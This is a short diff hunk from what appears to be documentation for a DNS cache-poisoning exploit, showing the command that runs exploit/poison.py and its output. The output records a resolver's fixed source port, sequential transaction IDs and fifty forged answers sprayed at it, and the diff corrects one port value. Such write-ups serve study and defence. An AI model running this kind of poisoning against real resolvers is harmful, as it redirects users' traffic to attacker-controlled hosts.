@@ -77,7 +77,7 @@ python3 exploit/poison.py --resolver 18301 --attacker-ns 18304
 Real output:
 
 ```
-[*] resolver queried us: sport=58282 txid=58282
+[*] resolver queried us: sport=18303 txid=58282
 [*] resolver queried us: sport=18303 txid=58283
 [*] source port fixed: True; txid step: 1
 [*] sprayed 50 forged answers to port 18303 (txids 58284..58333)
